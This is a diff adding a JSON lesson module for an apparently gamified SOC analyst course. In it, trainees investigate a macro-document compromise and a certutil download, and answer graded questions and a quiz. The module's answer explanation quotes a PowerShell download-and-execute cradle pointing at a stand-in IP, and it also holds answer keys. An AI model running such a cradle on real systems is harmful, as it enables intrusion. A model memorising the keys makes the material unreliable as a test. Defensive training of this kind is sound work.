@@ -1,0 +1,113 @@
+{
+  "id": "w1d3",
+  "day": 3,
+  "title": "Eyes on the Endpoint",
+  "subtitle": "Sysmon, process trees, LOLBins, encoded PowerShell, persistence",
+  "lesson": "lesson.md",
+  "intro": {
+    "npc": "mei",
+    "lines": [
+      "Mei Tanaka, Incident Response. When you escalate, it lands on my desk, so I'll tell you what I need.",
+      "Finance just tripped the 'Office spawned a shell' rule on FIN-WS07. That's almost never benign.",
+      "Give me the whole chain: entry, execution, persistence, C2. And decode anything that's encoded. I don't want to see base64 in your notes."
+    ]
+  },
+  "tickets": [
+    {
+      "id": "NSS-1201",
+      "title": "Office application spawned a command shell",
+      "kind": "alert",
+      "priority": "P1",
+      "slaMinutes": 30,
+      "from": "Splunk alert",
+      "alert": {
+        "rule": "ENDPOINT - Office Application Spawning Shell",
+        "severity": "High",
+        "time": "2026-03-05 09:41 UTC",
+        "host": "FIN-WS07",
+        "summary": "An Office process started cmd.exe / powershell.exe.",
+        "fields": { "EventID": "1", "Image": "C:\\Windows\\System32\\cmd.exe", "User": "HALCYON\\m.chen" }
+      },
+      "brief": "Reconstruct the full process tree on FIN-WS07 around 09:41 UTC on 5 March, then follow what the malware did next.\n\n```spl\nindex=sysmon host=FIN-WS07 earliest=\"03/05/2026:09:35:00\" latest=\"03/05/2026:10:00:00\"\n| sort _time\n| table _time EventID ParentImage Image CommandLine TargetFilename TargetObject DestinationIp\n```\nYou'll need **CyberChef** for the encoded command.",
+      "questions": [
+        { "id": "q1", "q": "Which Office application started the malicious chain? (executable name)", "answer": "s5.office_app", "mode": "text", "placeholder": "NAME.EXE", "points": 5 },
+        { "id": "q2", "q": "What is the file name of the malicious document?", "answer": "s5.document", "mode": "text", "placeholder": "filename.ext", "points": 10,
+          "hints": ["Look at the Office application's CommandLine, or the EID 11 file created by OUTLOOK.EXE."] },
+        { "id": "q3", "q": "Which process is the direct parent of powershell.exe?", "answer": "s5.parent_of_powershell", "mode": "text", "placeholder": "name.exe", "points": 5 },
+        { "id": "q4", "q": "Decode the PowerShell `-enc` payload. What URL does it download from?", "answer": "s5.download_url", "mode": "url", "placeholder": "http://...", "points": 20,
+          "hints": ["CyberChef: From Base64, then Decode text UTF-16LE.", "The proxy log (`index=proxy`) also shows the request, but decode it anyway. That's the skill."] },
+        { "id": "q5", "q": "Full path of the file PowerShell dropped to disk?", "answer": "s5.dropped_file", "mode": "path", "placeholder": "C:\\...", "points": 10,
+          "hints": ["Sysmon EventID 11, Image = powershell.exe."] },
+        { "id": "q6", "q": "The dropped file made itself persistent. What registry **value name** did it create under the Run key?", "answer": "s5.persistence_value", "mode": "text", "placeholder": "ValueName", "points": 10,
+          "hints": ["EventID 13, look at the end of TargetObject."] },
+        { "id": "q7", "q": "SHA256 hash of the dropped executable?", "answer": "s5.sha256", "mode": "text", "placeholder": "64 hex chars", "points": 10,
+          "hints": ["The EID 1 event where Image is the dropped file has a Hashes field."] },
+        { "id": "q8", "q": "What IP does the dropped executable connect to (its C2)?", "answer": "s5.c2_ip", "mode": "ip", "placeholder": "x.x.x.x", "points": 10,
+          "hints": ["EventID 3 with Image = the dropped file."] }
+      ],
+      "labCheck": {
+        "id": "d3-encoded-powershell",
+        "title": "Saved report: NSS - Encoded PowerShell",
+        "instructions": "Build a hunting search that finds **PowerShell launched with an encoded command** in Sysmon process-creation events, and shows at least `_time host User ParentImage CommandLine`. Save it as a **Report** named `NSS - Encoded PowerShell`. It must catch FIN-WS07 and stay quiet (20 rows max), so don't match every PowerShell launch.",
+        "points": 25
+      },
+      "resolve": {
+        "classification": "TP",
+        "severity": ["High", "Critical"],
+        "escalate": true,
+        "notesMustMention": ["FIN-WS07", "m.chen", "198.51.100.88|203.0.113.140", "OneDriveUpdate|updater.exe"],
+        "explanation": "**True Positive: malicious macro document, endpoint compromised.**\n\n- **Entry (T1566.001):** m.chen opened `Invoice_March_4471.docm` from Outlook.\n- **Execution (T1204.002, T1059.001):** WINWORD.EXE → cmd.exe → hidden PowerShell running `IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.88/a.ps1')`.\n- **Drop + persistence (T1547.001):** `C:\\Users\\m.chen\\AppData\\Roaming\\Microsoft\\updater.exe`, Run value `OneDriveUpdate`.\n- **C2 (T1071.001):** updater.exe checks in to `203.0.113.140` (cdn-sync.example) over 443 every ~2 minutes until 10:30.\n\n**Escalate (P1).** Recommend: isolate FIN-WS07, reset m.chen's credentials, block 198.51.100.88 and 203.0.113.140/cdn-sync.example, search the estate for the SHA256 and the domain, and find the original email to purge it from other mailboxes. (Spoiler: that C2 IP comes back on Friday.)"
+      }
+    },
+    {
+      "id": "NSS-1202",
+      "title": "certutil used to download a file",
+      "kind": "alert",
+      "priority": "P3",
+      "slaMinutes": 60,
+      "from": "Splunk alert",
+      "alert": {
+        "rule": "ENDPOINT - Certutil URL Download",
+        "severity": "Medium",
+        "time": "2026-03-05 13:20 UTC",
+        "host": "IT-WS02",
+        "summary": "certutil.exe executed with -urlcache -f (file download).",
+        "fields": { "EventID": "1", "Image": "C:\\Windows\\System32\\certutil.exe" }
+      },
+      "brief": "certutil is a classic LOLBin for downloads. It's also something lazy admins use. Decide which this is, using who, where from, and asset context.",
+      "questions": [
+        { "id": "q1", "q": "Which user ran certutil?", "answer": "s6.user", "mode": "text", "placeholder": "user (without domain)", "points": 10,
+          "hints": ["`index=sysmon EventID=1 Image=*certutil.exe | table _time host User CommandLine`"] },
+        { "id": "q2", "q": "Which host name was the file downloaded from?", "answer": "s6.domain", "mode": "text", "placeholder": "hostname / domain", "points": 10 },
+        { "id": "q3", "q": "What IP does that name resolve to?", "answer": "s6.dest_ip", "mode": "ip", "placeholder": "x.x.x.x", "points": 10,
+          "hints": ["Sysmon EID 3 from certutil, or `index=network sourcetype=nss:dns query=...`"] },
+        { "id": "q4", "q": "According to `nss_assets`, what is that server?", "options": ["An unknown external host", "The internal software repository", "A domain controller", "The web proxy"], "answer": 1, "points": 10,
+          "hints": ["`| inputlookup nss_assets | search ip=10.10.3.15`"] },
+        { "id": "q5", "q": "According to `nss_identities`, is this user an admin?", "options": ["Yes", "No"], "answer": 0, "points": 5 }
+      ],
+      "resolve": {
+        "classification": "BTP",
+        "severity": "Low",
+        "escalate": false,
+        "notesMustMention": ["j.okafor", "sw.halcyon.local|SW-REPO01|10.10.3.15"],
+        "explanation": "**Benign True Positive.** IT Support Lead j.okafor used certutil on their own IT workstation to fetch the 7-Zip installer from the **internal software repository** (sw.halcyon.local / SW-REPO01). Right person, internal source, known software.\n\n**Still worth a note:** certutil downloads are hard to tell apart from attacks at a glance. Recommend IT use approved deployment tooling, and consider tuning the rule to suppress downloads from `sw.halcyon.local` by IT admins only, never globally."
+      }
+    }
+  ],
+  "quiz": {
+    "minutes": 10,
+    "passPct": 70,
+    "questions": [
+      { "q": "Which Sysmon EventID records a process starting?", "options": ["1", "3", "11", "13"], "answer": 0 },
+      { "q": "Which Sysmon EventID records a registry value being written?", "options": ["10", "11", "12", "13"], "answer": 3 },
+      { "q": "Sysmon EID 10 where TargetImage is lsass.exe most likely indicates...", "options": ["A browser update", "Credential dumping", "DNS tunnelling", "Normal logon"], "answer": 1 },
+      { "q": "Which parent → child pair is the strongest red flag?", "options": ["explorer.exe → chrome.exe", "services.exe → svchost.exe", "EXCEL.EXE → powershell.exe", "svchost.exe → taskhostw.exe"], "answer": 2 },
+      { "q": "PowerShell -EncodedCommand text is base64 of which encoding?", "options": ["ASCII", "UTF-8", "UTF-16LE", "EBCDIC"], "answer": 2 },
+      { "q": "Why use ProcessGuid rather than ProcessId to link parent and child?", "options": ["GUIDs are shorter", "PIDs are reused; GUIDs are unique", "Splunk can't search PIDs", "PIDs are encrypted"], "answer": 1 },
+      { "q": "Which is a LOLBin commonly abused for downloading files?", "options": ["notepad.exe", "certutil.exe", "calc.exe", "taskmgr.exe"], "answer": 1 },
+      { "q": "A file named svchost.exe runs from C:\\Users\\bob\\AppData\\Roaming\\. Best reading?", "options": ["Normal Windows behaviour", "Suspicious masquerading", "A Windows update", "A browser cache file"], "answer": 1 },
+      { "q": "Which registry path is a classic per-user persistence location?", "options": ["HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run", "HKLM\\SYSTEM\\Select", "HKCU\\Control Panel\\Desktop", "HKLM\\HARDWARE"], "answer": 0 },
+      { "q": "You have a suspicious file hash. What should you NOT do with a company file?", "options": ["Search VirusTotal by hash", "Search your estate for the hash", "Upload the file itself to public VirusTotal", "Block the hash in EDR"], "answer": 2, "explain": "Uploading shares the file (and possibly company data) with everyone who has VT access." }
+    ]
+  }
+}
